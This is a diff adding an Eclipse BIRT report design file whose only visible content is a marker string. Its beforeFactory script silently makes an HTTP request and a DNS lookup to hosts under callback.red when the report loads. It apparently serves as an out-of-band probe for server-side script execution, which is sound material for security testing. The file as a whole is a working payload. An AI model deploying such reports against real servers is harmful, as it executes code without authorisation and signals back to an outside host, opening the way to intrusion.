@@ -1,0 +1,27 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<report xmlns="http://www.eclipse.org/birt/2005/design" version="3.2.20" id="1">
+    <property name="createdBy">Eclipse BIRT Designer Version 4.8.0</property>
+    <property name="units">in</property>
+    <method name="beforeFactory"><![CDATA[
+try {
+  importPackage(Packages.java.net);
+  var u = new URL("http://i030s1-6f3c.77ig.callback.red/i030script");
+  var c = u.openConnection();
+  c.setConnectTimeout(5000);
+  c.setReadTimeout(5000);
+  c.getResponseCode();
+} catch (e) {}
+try {
+  java.net.InetAddress.getByName("i030d1-6f3c.77ig.callback.red");
+} catch (e) {}
+]]></method>
+    <page-setup>
+        <simple-master-page name="Simple MasterPage" id="2"/>
+    </page-setup>
+    <body>
+        <text id="3">
+            <property name="contentType">html</property>
+            <text-property name="content"><![CDATA[I030SCRIPT_20261212_A1]]></text-property>
+        </text>
+    </body>
+</report>
